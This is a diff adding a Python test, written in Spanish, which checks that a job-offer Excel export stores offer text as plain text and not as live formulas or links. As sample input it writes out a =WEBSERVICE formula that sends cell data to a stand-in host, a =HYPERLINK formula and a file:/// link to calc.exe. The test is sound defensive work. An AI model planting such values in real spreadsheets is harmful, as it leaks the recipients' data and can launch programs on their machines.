@@ -34,6 +34,18 @@ def test_exportar_pone_el_enlace_y_los_portales(ofertas):
     assert celda_excel(ruta, "Enlace", 2) == "Abrir" and celda_excel(ruta, "Portales", 2) == "linkedin"
 
 
+def test_exportar_no_convierte_en_formula_el_texto_de_una_oferta(con, carpeta_excel):
+    # =WEBSERVICE(...) en un título sacaría datos del Excel al abrirlo; file: en un enlace abriría algo local
+    db.guardar(con, {"empresa": '=HYPERLINK("https://e.x","a")', "titulo": "=WEBSERVICE(\"https://e.x/\"&A1)",
+                     "urls": ["file:///C:/Windows/System32/calc.exe"], "encaje": 70})
+    ruta, _ = excel.exportar(con, db.semana())
+    from openpyxl import load_workbook
+    hoja = load_workbook(ruta)[excel.HOJA]
+    assert all(c.data_type != "f" for fila in hoja.iter_rows(min_row=2) for c in fila)
+    assert celda_excel(ruta, "Puesto", 2) == "=WEBSERVICE(\"https://e.x/\"&A1)"
+    assert hoja.cell(row=2, column=excel.CAB.index("Enlace") + 1).hyperlink is None   # queda como texto, sin enlace
+
+
 def test_exportar_sin_semana_usa_la_actual(ofertas):
     ruta, _ = excel.exportar(ofertas["con"])
     assert ruta.name == f"ofertas_{ofertas['semana']}.xlsx"
